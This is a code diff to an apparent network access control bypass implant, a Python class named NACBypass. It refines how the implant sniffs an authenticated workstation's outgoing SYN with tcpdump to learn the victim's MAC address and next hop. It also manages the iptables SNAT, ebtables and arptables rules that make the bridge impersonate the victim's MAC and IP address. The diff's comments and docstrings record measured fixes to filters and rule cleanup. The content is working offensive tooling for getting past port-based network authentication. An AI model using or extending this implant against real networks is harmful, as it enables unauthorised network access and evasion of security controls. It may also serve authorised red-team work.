@@ -616,6 +616,12 @@ class NACBypass:
         # `stop()` ends at `_phase = "idle"`, the same phase as "never
         # started".
         self._rewrite_attempted = False
+        # The address the three `iptables SNAT` rules actually rewrite
+        # to, which is **not** always `victim_ip`: `configure_network`
+        # may refuse the static pair and take a DHCP lease instead, and
+        # then those rules point at an address the bridge does not
+        # hold. See `_snat_rules`.
+        self._snat_ip = None
         # What a teardown could not undo, as sentences for whoever
         # recovers the device. Declared here with its siblings rather
         # than created inside `stop()`, so a reader of this list sees
@@ -808,10 +814,42 @@ class NACBypass:
         host's identity goes to a workstation's MAC and dies. The
         one-shot spent on a default route pointing at a printer.
 
-        The next hop is `macs[1]`: the destination, refused when it is
-        the broadcast address, this implant, or the host itself -- the
-        last being a SYN *towards* the host rather than from it, which
-        the `-i downstream` capture also sees.
+        **The direction is the capture's, because the frame cannot say
+        it.** This docstring used to claim the destination was "refused
+        when it is ... the host itself -- the last being a SYN
+        *towards* the host rather than from it", and the code refused
+        `destination == source`, which is a different test and never
+        that one. There was no direction test at all, and `victim_mac`
+        is not known yet here, so there could not be: the reader
+        attributed `macs[0]` to the host unconditionally.
+
+        Two things the capture now says instead, each measured on a
+        real bridge with the two sides in network namespaces:
+
+          * `-Q in` -- frames **arriving** on the downstream port, which
+            are the ones the host's side sent. A SYN from outside
+            *towards* the host is forwarded *out* of that port, so it is
+            excluded: measured, 1 frame for the host's own SYN and 0 for
+            one addressed to it. The filter primitive `inbound` is not
+            the same thing and did not match the host's own frame at
+            all -- also measured, so the flag and not the keyword.
+          * `tcp[13] & 18 == 2` -- SYN and **not** ACK. The shipped
+            `tcp[13] & 2 != 0` matched a SYN-**ACK** too, and with `-c
+            1` taking whichever frame came first that is every
+            *response* to every connection the host makes. Measured
+            against a crafted pcap: the old filter matched 2 of 2
+            frames, the new one 1 of 2, and the one it keeps is the
+            SYN.
+
+        What the old pair cost: for an inbound frame the two identities
+        came out exactly swapped, so the bridge took the **default
+        gateway's** MAC and IPv4 address and pointed the device's only
+        default route at the authenticated workstation. The same
+        outcome round 52 called Critical for `_discover_via_arp`,
+        through the reader written to replace it.
+
+        The destination is still refused when it is the broadcast
+        address, this implant, the sender itself, or any group address.
 
         None for the next hop when the capture showed nothing usable.
         That is not a failure: `discover_hosts` then falls back to the
@@ -828,11 +866,12 @@ class NACBypass:
         # `discover_hosts` refuses and the irreversible rung is never
         # offered, and the port this rung taps is the one a workstation
         # is on, which is an access port. What a mismatched frame can
-        # do is covered by the group-address guard below and by the ARP
+        # do is covered by the group-address guards below and by the ARP
         # arm, which accepts only a unicast next hop.
         r = _run(
             f"timeout {min(self.discovery_timeout, 30)} "
-            f"tcpdump -i {self.downstream} -c 1 -e -nn 'tcp[13] & 2 != 0'",
+            f"tcpdump -Q in -i {self.downstream} -c 1 -e -nn "
+            f"'tcp[13] & 18 == 2'",
             check=False,
         )
         output = r.stdout + r.stderr
@@ -843,7 +882,12 @@ class NACBypass:
             if len(macs) < 2:
                 continue
             source, destination = macs[0], macs[1]
-            if source in ("ff:ff:ff:ff:ff:ff", self.implant_mac):
+            if (source in ("ff:ff:ff:ff:ff:ff", self.implant_mac)
+                    or _is_group_mac(source)):
+                # A group **source** is nobody's frame either, and the
+                # guard was on the destination alone: measured, a line
+                # with `33:33:00:00:00:16` as the sender came back with
+                # that address as the host.
                 continue
             victim = source
             if (destination not in ("ff:ff:ff:ff:ff:ff", self.implant_mac,
@@ -851,18 +895,17 @@ class NACBypass:
                     and not _is_group_mac(destination)):
                 next_hop = destination
             break
-        if victim is None:
-            # The reading this method had: any MAC in the output that is
-            # neither broadcast nor this implant's. Kept as the fallback
-            # for a line shape the pair-wise read above does not
-            # recognise, because a victim MAC is what the whole sequence
-            # needs and a next hop is only what makes it aim well.
-            for mac in re.findall(r"([0-9a-f]{2}(?::[0-9a-f]{2}){5})",
-                                  output, re.I):
-                if mac.lower() not in ("ff:ff:ff:ff:ff:ff",
-                                       self.implant_mac):
-                    victim = mac.lower()
-                    break
+        # **No "any MAC in the output" fallback.** One stood here for
+        # "a line shape the pair-wise read does not recognise", and
+        # there is no such shape: `tcpdump -e` prints `src > dst` for
+        # every frame, so a line with exactly one MAC is not a frame at
+        # all. What the fallback did instead was accept what the
+        # careful read had just refused -- a group sender's destination,
+        # a group address on its own, the destination of a frame this
+        # implant sent -- each measured, and each of them a MAC the
+        # bridge would then be told to wear. Its removal costs nothing
+        # a real capture produces and `discover_hosts` refuses an
+        # unknown host, which is the safe direction.
         return victim, next_hop
 
     def _discover_via_arp(self, next_hop: Optional[str] = None) -> tuple:
@@ -1424,6 +1467,11 @@ class NACBypass:
                 f"iptables -t nat -A POSTROUTING -o {self.bridge} "
                 f"-p icmp -j SNAT --to {self.victim_ip}"
             )
+            # **Recorded, because `configure_network` may take it back.**
+            # See `_snat_rules`: these rules name `victim_ip`, and the
+            # decision whether the bridge really takes that address is
+            # one phase later.
+            self._snat_ip = self.victim_ip
             logger.info("iptables SNAT to %s:%s", self.victim_ip, self.nat_port_range)
 
         # ── arptables: rewrite ARP source to victim MAC ──
@@ -1523,6 +1571,30 @@ class NACBypass:
                 gateway = self.gateway_ip
                 logger.info("Static IP %s gw %s on %s",
                             address, gateway, self.bridge)
+        if not address and self._snat_ip:
+            # **And the rules that named the address just discarded come
+            # off.** `apply_rewrite_rules` installs three `iptables
+            # SNAT --to <victim_ip>` rules one phase earlier, and both
+            # refusals above mean the bridge will not hold that
+            # address: every packet then left rewritten to an address
+            # that is not there. Measured on a real kernel with a real
+            # bridge: 0% packet loss without the rule, **100% with
+            # it** -- so the rung reported a take, spent the one-shot,
+            # and dropped all of its own traffic.
+            #
+            # `_snat_ip` is cleared as well as the rules deleted, so
+            # `_own_nat_rules` stops naming them: a teardown that claims
+            # to undo a rule nobody added is what that ledger exists to
+            # prevent.
+            logger.error(
+                "nac_bypass: the three SNAT rules to %s are being removed, "
+                "because this sequence is not giving the bridge that "
+                "address after all -- left in place they rewrite every "
+                "packet to an address the bridge does not hold",
+                self._snat_ip)
+            for command, spec in self._snat_rules():
+                _run_quiet("%s -D %s" % (command, spec))
+            self._snat_ip = None
         if not address:
             # **`if not address` and not `else`**, so this arm is the
             # fallback for a static pair this sequence does not believe
@@ -1805,17 +1877,38 @@ class NACBypass:
                      "PREROUTING -i %s -s %s -d %s -j dnat --to-destination %s"
                      % (self.upstream, self.gateway_mac, self.victim_mac,
                         self.implant_mac)))
-        if self.victim_ip:
-            for protocol in ("tcp", "udp"):
-                rules.append(
-                    ("iptables -t nat",
-                     "POSTROUTING -o %s -p %s -j SNAT --to %s:%s"
-                     % (self.bridge, protocol, self.victim_ip,
-                        self.nat_port_range)))
+        rules.extend(self._snat_rules())
+        return rules
+
+    def _snat_rules(self, address=None):
+        """The three L3 SNAT rules, as `(command, spec)`, or none.
+
+        **Keyed on `_snat_ip` and not on `victim_ip`.**
+        `apply_rewrite_rules` installs these one phase *before*
+        `configure_network` decides whether the static pair is
+        believable, and that decision can now refuse it -- a derivation
+        wider than one segment, or a gateway at the host's own address
+        -- and take a DHCP lease instead. The rules then rewrote every
+        packet's source to an address the bridge does not hold.
+        Measured on a real kernel with a real bridge: 0% packet loss
+        without the rule, **100% with it**. So `configure_network`
+        takes them off when it refuses, and this ledger stops naming
+        them, because a teardown that claims to undo a rule nobody
+        added is the thing this list exists to prevent.
+        """
+        target = self._snat_ip if address is None else address
+        if not target:
+            return []
+        rules = []
+        for protocol in ("tcp", "udp"):
             rules.append(
                 ("iptables -t nat",
-                 "POSTROUTING -o %s -p icmp -j SNAT --to %s"
-                 % (self.bridge, self.victim_ip)))
+                 "POSTROUTING -o %s -p %s -j SNAT --to %s:%s"
+                 % (self.bridge, protocol, target, self.nat_port_range)))
+        rules.append(
+            ("iptables -t nat",
+             "POSTROUTING -o %s -p icmp -j SNAT --to %s"
+             % (self.bridge, target)))
         return rules
 
     def _drop_own_nat_rules(self):
